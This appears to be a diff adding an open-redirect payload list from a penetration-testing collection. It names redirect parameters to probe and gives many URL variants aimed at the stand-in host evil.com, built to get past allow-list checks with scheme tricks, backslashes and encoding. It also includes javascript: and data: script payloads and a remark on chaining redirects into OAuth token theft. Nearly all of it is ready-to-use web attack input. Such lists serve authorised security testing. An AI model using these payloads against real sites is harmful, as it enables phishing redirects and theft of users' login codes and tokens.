@@ -1,0 +1,42 @@
+# Open Redirect Payloads
+# Test every redirect param: url, next, redirect, return, returnUrl, dest,
+# destination, continue, r, u, redirect_uri, callback, RelayState, image_url.
+# Target host below = evil.com (your controlled domain).
+
+# ── Basic ─────────────────────────────────────────────────────────────────────
+https://evil.com
+//evil.com
+http://evil.com
+/\evil.com
+\/\/evil.com
+
+# ── Scheme-relative / backslash tricks (parser differentials) ────────────────
+//evil.com/%2f..
+/%09/evil.com
+/%2f%2fevil.com
+https:evil.com
+https:/evil.com
+http://evil.com\@legit.com
+https://legit.com@evil.com
+https://legit.com.evil.com
+
+# ── Whitelist bypass when it checks "starts with legit.com" ───────────────────
+https://legit.com.evil.com
+https://evil.com?legit.com
+https://evil.com#legit.com
+https://evil.com\legit.com
+https://evil.com/legit.com
+
+# ── Encoding ──────────────────────────────────────────────────────────────────
+https://evil%E3%80%82com         # ideographic full stop
+https://evil%00.com
+%68%74%74%70%3a%2f%2fevil.com
+https://evil．com                 # unicode dot
+
+# ── Data / javascript scheme (if the sink is a raw href, not a 3xx) ──────────
+javascript:alert(document.domain)
+data:text/html,<script>alert(1)</script>
+
+# Impact framing: standalone open redirect is often Low/Informational. It is
+# reportable when chained — OAuth/SSO redirect_uri → code/token theft, or SSRF.
+# See exploit_chains/chains.json "open-redirect-oauth".
